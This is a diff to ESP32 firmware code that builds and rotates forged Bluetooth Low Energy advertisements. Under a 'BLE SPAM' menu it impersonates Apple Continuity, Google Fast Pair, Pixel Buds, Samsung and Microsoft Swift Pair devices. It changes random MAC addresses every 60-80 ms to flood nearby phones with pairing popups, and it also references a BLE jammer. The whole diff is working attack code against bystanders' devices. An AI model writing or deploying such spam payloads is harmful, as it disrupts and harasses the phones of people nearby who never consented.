@@ -50,7 +50,7 @@ bool bleStart() {
   }
 
   Serial.println("BLE: init...");
-  BLEDevice::init("ESP32-WT");
+  BLEDevice::init("");
   bleReady = BLEDevice::getInitialized();
   if (!bleReady) {
     Serial.println("BLE: init FAILED");
@@ -62,7 +62,7 @@ bool bleStart() {
 
   memset(&bleAdvParams, 0, sizeof(bleAdvParams));
   bleAdvParams.adv_int_min       = 0x20;   // 20 ms
-  bleAdvParams.adv_int_max       = 0x28;   // 25 ms (range 20-30 ms)
+  bleAdvParams.adv_int_max       = 0x30;   // 30 ms
   bleAdvParams.adv_type          = ADV_TYPE_NONCONN_IND;
   bleAdvParams.own_addr_type     = BLE_ADDR_TYPE_RANDOM;
   bleAdvParams.channel_map       = ADV_CHNL_ALL;
@@ -110,7 +110,7 @@ void bleRandomAddress(uint8_t* mac) {
 }
 
 // ---------------------------------------------------------------------------
-// Advertising payload builders
+// Advertising payload builders (raw AD structures, <= 31 bytes)
 // ---------------------------------------------------------------------------
 const uint16_t BLE_APPLE_MODELS[] = {
   0x0E20, 0x0A20, 0x0220, 0x0F20, 0x1320, 0x1420, 0x1020,
@@ -122,59 +122,42 @@ const uint16_t BLE_APPLE_MODELS[] = {
 constexpr uint8_t BLE_APPLE_MODEL_COUNT =
     (uint8_t)(sizeof(BLE_APPLE_MODELS) / sizeof(BLE_APPLE_MODELS[0]));
 
-// Nearby-info message type: 0x07 AirPods/Beats, 0x0F AppleTV setup,
-// 0x10 Apple Watch, 0x0E generic Apple device. Rotating the type lets the
-// same model table trigger every Continuity popup category.
-const uint8_t BLE_APPLE_KINDS[] = {0x07, 0x07, 0x07, 0x0F,
-                                   0x07, 0x10, 0x0E, 0x07};
-constexpr uint8_t BLE_APPLE_KIND_COUNT =
-    (uint8_t)(sizeof(BLE_APPLE_KINDS) / sizeof(BLE_APPLE_KINDS[0]));
-
 void bleBuildSourApple(uint8_t variant) {
-  uint8_t* p = blePayload;
+  // Full 31-byte Apple Continuity packet: 0x1E length, 0xFF manufacturer
+  // data, company 0x004C, Nearby Action and rotating model/RSSI bytes.
+  static const uint8_t APPLE_ACTIONS[] = {0x01, 0x02, 0x10, 0x07};
   uint16_t model = BLE_APPLE_MODELS[variant % BLE_APPLE_MODEL_COUNT];
+  uint8_t* p = blePayload;
 
-  p[0]  = 0x1E;
-  p[1]  = 0xFF;
-  p[2]  = 0x4C;
+  p[0]  = 0x1E;                       // 30 bytes follow: 31-byte AD packet
+  p[1]  = 0xFF;                       // manufacturer specific data
+  p[2]  = 0x4C;                       // Apple company ID 0x004C (LE)
   p[3]  = 0x00;
-  p[4]  = BLE_APPLE_KINDS[(variant / 4) % BLE_APPLE_KIND_COUNT];
+  p[4]  = 0x07;                       // Nearby Action
   p[5]  = 0x19;
-  p[6]  = 0x07;
-  p[7]  = (uint8_t)(model >> 8);
+  p[6]  = APPLE_ACTIONS[(variant / 4) % 4];
+  p[7]  = (uint8_t)(model >> 8);      // model bytes, big-endian on air
   p[8]  = (uint8_t)(model & 0xFF);
-  p[9]  = 0x55;
-  p[10] = (uint8_t)(((wtRandom() % 10) << 4) | (wtRandom() % 10));
-  p[11] = (uint8_t)(((wtRandom() % 8) << 4) | (wtRandom() % 10));
-  p[12] = (uint8_t)wtRandom();
-  p[13] = 0x00;
-  p[14] = 0x00;
-  for (uint8_t i = 15; i < 31; i++) p[i] = (uint8_t)wtRandom();
+  p[9]  = (uint8_t)(0xC0 | (wtRandom() & 0x1F));   // RSSI 0xC0..0xDF
+  for (uint8_t i = 10; i < 31; i++) p[i] = (uint8_t)wtRandom();
   blePayloadLen = 31;
 }
 
-const char* const BLE_SWIFT_NAMES[] = {
-  "Keyboard", "Mouse", "Headset", "Xbox Pad", "AirPods",
-  "Speaker", "iPhone", "Pixel", "Tablet", "Watch"
-};
-constexpr uint8_t BLE_SWIFT_NAME_COUNT =
-    (uint8_t)(sizeof(BLE_SWIFT_NAMES) / sizeof(BLE_SWIFT_NAMES[0]));
-
 void bleBuildSwiftPair(uint8_t variant) {
-  const char* name = BLE_SWIFT_NAMES[variant % BLE_SWIFT_NAME_COUNT];
-  uint8_t n = (uint8_t)strlen(name);
-  if (n > 20) n = 20;
-
+  (void)variant;
+  // Microsoft Swift Pair manufacturer data + complete local name "Surface ".
   uint8_t* p = blePayload;
-  p[0] = (uint8_t)(6 + n);
+  p[0] = 0x06;
   p[1] = 0xFF;
-  p[2] = 0x06;
+  p[2] = 0x06;                       // company ID 0x0006 (LE)
   p[3] = 0x00;
   p[4] = 0x03;
   p[5] = 0x00;
   p[6] = 0x80;
-  memcpy(p + 7, name, n);
-  blePayloadLen = (uint8_t)(7 + n);
+  p[7] = 0x09;                       // complete local name
+  p[8] = 0x09;
+  memcpy(p + 9, "Surface ", 8);
+  blePayloadLen = 17;
 }
 
 // Fast Pair model IDs. The first ten were already hardware-tested; the rest
@@ -202,53 +185,84 @@ const uint32_t BLE_FAST_MODELS[] = {
 constexpr uint8_t BLE_FAST_MODEL_COUNT =
     (uint8_t)(sizeof(BLE_FAST_MODELS) / sizeof(BLE_FAST_MODELS[0]));
 
+// Full Fast Pair packet: UUID list + service data + TX power.
 void bleBuildFastPairId(uint32_t model) {
   uint8_t* p = blePayload;
-  p[0] = 0x06;
-  p[1] = 0x16;
+  p[0] = 0x03;
+  p[1] = 0x03;                       // complete 16-bit UUID list
   p[2] = 0x2C;
-  p[3] = 0xFE;
-  p[4] = (uint8_t)((model >> 16) & 0xFF);
-  p[5] = (uint8_t)((model >> 8) & 0xFF);
-  p[6] = (uint8_t)(model & 0xFF);
-  blePayloadLen = 7;
+  p[3] = 0xFE;                       // Fast Pair 0xFE2C
+  p[4] = 0x06;
+  p[5] = 0x16;                       // service data, 16-bit UUID
+  p[6] = 0x2C;
+  p[7] = 0xFE;
+  p[8] = (uint8_t)((model >> 16) & 0xFF);
+  p[9] = (uint8_t)((model >> 8) & 0xFF);
+  p[10] = (uint8_t)(model & 0xFF);
+  p[11] = 0x02;
+  p[12] = 0x0A;                      // TX power level
+  p[13] = 0xF0;                      // -16 dBm
+  blePayloadLen = 14;
 }
 
 void bleBuildFastPair(uint8_t variant) {
   bleBuildFastPairId(BLE_FAST_MODELS[variant % BLE_FAST_MODEL_COUNT]);
 }
 
-// Samsung Galaxy Buds / Watch / SmartTag: manufacturer data (company ID
-// 0x0075) plus a Fast Pair service-data block for the pairing popup.
+// Google Pixel Buds family: Pro, A-Series, Buds 2 and the current Pro line.
+const uint32_t BLE_PIXEL_MODELS[] = {
+  0x821F66,  // Pixel Buds Pro
+  0xCD8256,  // Pixel Buds A-Series
+  0xF52494,  // Pixel Buds 2
+  0x9D8B4F   // Pixel Buds family (Pro 2)
+};
+constexpr uint8_t BLE_PIXEL_MODEL_COUNT =
+    (uint8_t)(sizeof(BLE_PIXEL_MODELS) / sizeof(BLE_PIXEL_MODELS[0]));
+
+void bleBuildPixelBuds(uint8_t variant) {
+  bleBuildFastPairId(BLE_PIXEL_MODELS[variant % BLE_PIXEL_MODEL_COUNT]);
+}
+
+// Samsung Galaxy Buds / Watch / SmartTag: 0x0E manufacturer data with
+// company ID 0x0075 and a rotating model block.
+const uint32_t BLE_SAMSUNG_MODELS[] = {
+  0xCD8256, 0x821F66, 0xF52494, 0x92BBBD
+};
+constexpr uint8_t BLE_SAMSUNG_MODEL_COUNT =
+    (uint8_t)(sizeof(BLE_SAMSUNG_MODELS) / sizeof(BLE_SAMSUNG_MODELS[0]));
+
 void bleBuildSamsung(uint8_t variant) {
-  static const uint32_t SAMSUNG_MODELS[3] = {0xCD8256, 0x821F66, 0xF52494};
-  uint32_t model = SAMSUNG_MODELS[variant % 3];
+  uint32_t model = BLE_SAMSUNG_MODELS[variant % BLE_SAMSUNG_MODEL_COUNT];
 
   uint8_t* p = blePayload;
-  p[0] = 0x09;
+  p[0] = 0x0E;
   p[1] = 0xFF;
   p[2] = 0x75;                 // Samsung company ID 0x0075 (LE)
   p[3] = 0x00;
-  p[4] = 0x01;
-  p[5] = 0x00;
-  p[6] = (uint8_t)(variant % 3);
-  p[7] = (uint8_t)wtRandom();
-  p[8] = (uint8_t)wtRandom();
-  p[9] = (uint8_t)wtRandom();
+  p[4] = 0x42;
+  p[5] = (uint8_t)((model >> 16) & 0xFF);
+  p[6] = (uint8_t)((model >> 8) & 0xFF);
+  p[7] = (uint8_t)(model & 0xFF);
+  p[8] = 0x01;
+  p[9] = 0x00;
+  for (uint8_t i = 10; i < 15; i++) p[i] = (uint8_t)wtRandom();
+  blePayloadLen = 15;
+}
 
-  p[10] = 0x06;
-  p[11] = 0x16;
-  p[12] = 0x2C;
-  p[13] = 0xFE;
-  p[14] = (uint8_t)((model >> 16) & 0xFF);
-  p[15] = (uint8_t)((model >> 8) & 0xFF);
-  p[16] = (uint8_t)(model & 0xFF);
-  blePayloadLen = 17;
+// Popular Mix: alternate the strongest Apple / Pixel / Samsung / Fast Pair
+// identities so a nearby phone sees a dense, mixed pairing surface.
+void bleBuildPopularMix(uint8_t variant) {
+  switch (variant & 3) {
+    case 0:  bleBuildSourApple(variant); break;
+    case 1:  bleBuildPixelBuds(variant); break;
+    case 2:  bleBuildSamsung(variant);   break;
+    default: bleBuildFastPair(variant);  break;
+  }
 }
 
 // Other brands: manufacturer data with the real SIG company ID plus Fast Pair.
 void bleBuildOther(uint8_t profile, uint8_t variant) {
-  static const uint16_t OTHER_CIDS[BLE_OTHER_COUNT] = {
+  static const uint16_t OTHER_CIDS[BLE_OTHER_MIX] = {
     0x08A9,  // Vivo
     0x079A,  // Oppo
     0x08CA,  // Realme
@@ -256,26 +270,16 @@ void bleBuildOther(uint8_t profile, uint8_t variant) {
     0x038F,  // Xiaomi / Redmi
     0x027D,  // Huawei / Honor
     0x012D,  // Sony
-    0x0057,  // JBL / Harman
-    0x0000,  // Mix (resolved below)
-    0x0000   // Popular Mix (Apple/Fast Pair alternation)
+    0x0057   // JBL / Harman
   };
 
   if (profile >= BLE_OTHER_COUNT) profile = 0;
   if (profile == BLE_OTHER_POPULAR) {
-    // Mass-market mix: only the four Pixel Buds models plus Pixel Watch on
-    // the Fast Pair side, alternating with Apple AirPods/Beats packets.
-    static const uint32_t POPULAR_PIXEL[] = {
-      0xCD8256, 0x821F66, 0xF52494, 0x9D8B4F, 0x92BBBD
-    };
-    if (variant & 1) {
-      bleBuildSourApple(variant);
-    } else {
-      bleBuildFastPairId(POPULAR_PIXEL[(variant / 2) % 5]);
-    }
+    bleBuildPopularMix(variant);
     return;
   }
   if (profile == BLE_OTHER_MIX) profile = (uint8_t)(variant % BLE_OTHER_MIX);
+
   uint16_t cid = OTHER_CIDS[profile];
   uint32_t model = BLE_FAST_MODELS[variant % BLE_FAST_MODEL_COUNT];
 
@@ -301,10 +305,16 @@ void bleBuildOther(uint8_t profile, uint8_t variant) {
   blePayloadLen = 17;
 }
 
+const char* bleSpamModeName(uint8_t mode) {
+  // The Fast Pair slot is presented as Popular Mix in v1.8.2.
+  if (mode == BLE_SPAM_FAST_PAIR) return "Popular Mix";
+  if (mode >= BLE_SPAM_MODE_COUNT) return "?";
+  return BLE_SPAM_NAMES[mode];
+}
+
 const char* bleSpamModeLabel() {
   if (bleSpamMode == BLE_SPAM_OTHER) return BLE_OTHER_NAMES[bleOtherProfile];
-  if (bleSpamMode >= BLE_SPAM_MODE_COUNT) return "?";
-  return BLE_SPAM_NAMES[bleSpamMode];
+  return bleSpamModeName(bleSpamMode);
 }
 
 void bleBuildRandom() {
@@ -317,25 +327,35 @@ void bleBuildRandom() {
   blePayloadLen = 31;
 }
 
-// One advertising cycle: stop -> wait idle -> random MAC -> payload -> start.
+// Samsung and Swift Pair need a connectable PDU; the rest stay non-connectable.
+static esp_ble_adv_type_t bleSpamAdvType() {
+  switch (bleSpamMode) {
+    case BLE_SPAM_SWIFT_PAIR:
+    case BLE_SPAM_SAMSUNG:
+      return ADV_TYPE_IND;
+    default:
+      return ADV_TYPE_NONCONN_IND;
+  }
+}
+
+// One advertising cycle: stop -> 10 ms -> random static MAC -> raw AD -> start.
 void bleAdvertiseOnce() {
   if (!bleReady) return;
 
-  if (bleAdvActive) {
-    bleAdvStopped = false;
-    esp_ble_gap_stop_advertising();
-
-    // Wait for ESP_GAP_BLE_ADV_STOP_COMPLETE_EVT (bounded, never blocks UI).
-    uint32_t t0 = millis();
-    while (!bleAdvStopped && (uint32_t)(millis() - t0) < 40) delay(1);
-    if (!bleAdvStopped) bleErrors++;
-    bleAdvActive = false;
-  }
+  esp_ble_gap_stop_advertising();
+  delay(10);
+  bleAdvActive = false;
 
   bleRandomAddress(bleMac);
-
   esp_err_t errAddr = esp_ble_gap_set_rand_addr(bleMac);
   esp_err_t errData = esp_ble_gap_config_adv_data_raw(blePayload, blePayloadLen);
+
+  bleAdvParams.adv_int_min       = 0x20;
+  bleAdvParams.adv_int_max       = 0x30;
+  bleAdvParams.own_addr_type     = BLE_ADDR_TYPE_RANDOM;
+  bleAdvParams.channel_map       = ADV_CHNL_ALL;
+  bleAdvParams.adv_filter_policy = ADV_FILTER_ALLOW_SCAN_ANY_CON_ANY;
+
   esp_err_t errStart = esp_ble_gap_start_advertising(&bleAdvParams);
 
   if (errStart == ESP_OK) {
@@ -360,6 +380,7 @@ void bleJammerStart() {
 
   bleSent = 0; bleCycles = 0; bleLastCycle = 0;
   bleStartMs = millis(); bleErrors = 0;
+  bleAdvParams.adv_type = ADV_TYPE_NONCONN_IND;
 
   bleBuildRandom();
   bleAdvertiseOnce();
@@ -375,15 +396,24 @@ void bleSpamStart() {
     return;
   }
 
+  // The spam engine owns the radio: stop any scanner before raw advertising.
+  if (bleScanActive) {
+    BLEScan* scan = BLEDevice::getScan();
+    if (scan != nullptr) scan->stop();
+    bleScanActive = false;
+  }
+
   bleSent = 0; bleCycles = 0; bleLastCycle = 0;
-  bleStartMs = millis(); bleErrors = 0;
+  bleStartMs = millis(); bleErrors = 0; bleVariant = 0;
+  bleAdvParams.adv_type = bleSpamAdvType();
 
   switch (bleSpamMode) {
-    case BLE_SPAM_SWIFT_PAIR: bleBuildSwiftPair(0); break;
-    case BLE_SPAM_FAST_PAIR:  bleBuildFastPair(0);  break;
-    case BLE_SPAM_SAMSUNG:    bleBuildSamsung(0);   break;
+    case BLE_SPAM_SWIFT_PAIR: bleBuildSwiftPair(0);    break;
+    case BLE_SPAM_FAST_PAIR:  bleBuildPopularMix(0);   break;
+    case BLE_SPAM_SAMSUNG:    bleBuildSamsung(0);      break;
+    case BLE_SPAM_PIXEL_BUDS: bleBuildPixelBuds(0);    break;
     case BLE_SPAM_OTHER:      bleBuildOther(bleOtherProfile, 0); break;
-    default:                  bleBuildSourApple(0); break;
+    default:                  bleBuildSourApple(0);    break;
   }
 #ifdef WT_RAW_SELFTEST
   Serial.printf("BLE spam start: mode=%s other=%s cid=%02X%02X len=%u\n",
@@ -643,25 +673,29 @@ void serviceBleSpam() {
   if (wtPhase != 1 || !bleReady) return;
 
   uint32_t now = millis();
-  // 80-120 ms per payload/MAC: several 20-25 ms advertisements go out for
-  // each identity, which is what makes Android/iOS show the pairing popup
-  // reliably on 2022-2023 phones.
-  uint16_t period = (uint16_t)(80 + (bleCycles % 5) * 10);   // 80..120 ms
+  // Non-blocking rotation every 60-80 ms; the raw GAP engine installs a new
+  // static random MAC and AD payload on every step.
+  uint16_t period = (uint16_t)(60 + (bleCycles % 3) * 10);   // 60..80 ms
   if ((uint32_t)(now - bleLastCycle) < period) return;
   bleLastCycle = now;
   bleCycles++;
   bleVariant++;
 
+  bleAdvParams.adv_type = bleSpamAdvType();
+
   switch (bleSpamMode) {
     case BLE_SPAM_SWIFT_PAIR: bleBuildSwiftPair(bleVariant); break;
-    case BLE_SPAM_FAST_PAIR:  bleBuildFastPair(bleVariant);  break;
+    case BLE_SPAM_FAST_PAIR:  bleBuildPopularMix(bleVariant); break;
     case BLE_SPAM_SAMSUNG:    bleBuildSamsung(bleVariant);   break;
+    case BLE_SPAM_PIXEL_BUDS: bleBuildPixelBuds(bleVariant); break;
     case BLE_SPAM_OTHER:      bleBuildOther(bleOtherProfile, bleVariant); break;
     default:                  bleBuildSourApple(bleVariant); break;
   }
   bleAdvertiseOnce();
 
-  if ((uint32_t)(now - wtUiTick) >= 200) {
+  // The screen is not a live screen for BLE Spam: repaint at most every
+  // 250 ms so the CPU spends its time on advertising, not I2C frames.
+  if ((uint32_t)(now - wtUiTick) >= 250) {
     wtUiTick = now;
     uiDirty = true;
   }
@@ -797,6 +831,16 @@ void handleBleJammerKey(char key) {
 }
 
 void handleBleSpamKey(char key) {
+  // `*` leaves the tool: make sure raw advertising is stopped even if the
+  // central menu handler did not run the full BLE shutdown path.
+  if (key == '*') {
+    esp_ble_gap_stop_advertising();
+    bleAdvActive = false;
+    wtPhase = 0;
+    uiDirty = true;
+    return;
+  }
+
   if (wtPhase == 0) {
     if (bleSpamOtherMenu) {
       if (key == 'A') {
@@ -1117,8 +1161,11 @@ void drawBleSpamScreen() {
     }
 
     drawHeader("BLE SPAM MODE");
-    for (uint8_t r = 0; r < BLE_SPAM_MODE_COUNT; r++) {
-      drawRow(11 + (int16_t)r * 9, BLE_SPAM_NAMES[r], r == wtSel);
+    listWindow(BLE_SPAM_MODE_COUNT, wtSel, VISIBLE_ITEMS, &bleSpamTop);
+    for (uint8_t r = 0; r < VISIBLE_ITEMS; r++) {
+      uint8_t idx = (uint8_t)(bleSpamTop + r);
+      if (idx >= BLE_SPAM_MODE_COUNT) break;
+      drawRow(11 + (int16_t)r * 9, bleSpamModeName(idx), idx == wtSel);
     }
     printFooter("A/B  #start  *exit");
     return;
